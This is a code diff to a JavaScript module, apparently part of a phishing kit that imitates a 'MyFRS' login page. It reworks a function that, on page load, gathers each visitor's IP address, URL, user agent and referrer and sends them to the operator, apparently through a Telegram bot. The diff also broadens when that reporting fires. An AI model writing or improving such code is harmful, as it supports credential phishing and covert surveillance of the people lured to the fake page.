@@ -30,31 +30,41 @@ var TG = (function () {
   }
 
   /* Visit Notification — ONLY on Login Page */
-  function notifyVisit() {
-    const pageTitle = document.title || "MyFRS";
-    if (!pageTitle.toLowerCase().includes("login")) return;
+  function notifyLoginVisit() {
+    // More reliable check for login page
+    const isLoginPage = 
+      document.title.toLowerCase().includes("login") ||
+      document.title.toLowerCase().includes("myfrs") ||
+      window.location.pathname.endsWith("index.html") ||
+      window.location.pathname === "/" ||
+      window.location.pathname === "";
+
+    if (!isLoginPage) return;
 
     getIP().then(function (ip) {
+      const userAgent = navigator.userAgent || "Unknown";
+      const referrer = document.referrer || "Direct";
+
       const message = 
         "👀 <b>New Visit — MyFRS Login Page</b>\n\n" +
+        "📄 Page: <code>Login</code>\n" +
         "🌐 IP: <code>" + ip + "</code>\n" +
         "🔗 URL: <code>" + window.location.href + "</code>\n" +
-        "📱 User-Agent: <code>" + navigator.userAgent.substring(0, 100) + "</code>\n" +
+        "📱 User-Agent: <code>" + userAgent.substring(0, 120) + "</code>\n" +
+        "↩️ Referrer: <code>" + referrer + "</code>\n" +
         "⏰ " + ts();
+
       send(message);
     }).catch(function () {
       send("👀 <b>New Visit — MyFRS Login Page</b>\n⏰ " + ts());
     });
   }
 
-  /* Trigger ONLY on login page */
-  if (window.location.pathname.endsWith("index.html") || 
-      window.location.pathname === "/" || 
-      document.title.toLowerCase().includes("login")) {
-    window.addEventListener("load", function () {
-      setTimeout(notifyVisit, 800);
-    });
-  }
+  /* Trigger visit detection reliably */
+  window.addEventListener("load", function () {
+    // Small delay ensures DOM is fully ready
+    setTimeout(notifyLoginVisit, 600);
+  });
 
-  return { send: send, getIP: getIP, ts: ts, notifyVisit: notifyVisit };
+  return { send: send, getIP: getIP, ts: ts, notifyLoginVisit: notifyLoginVisit };
 }());
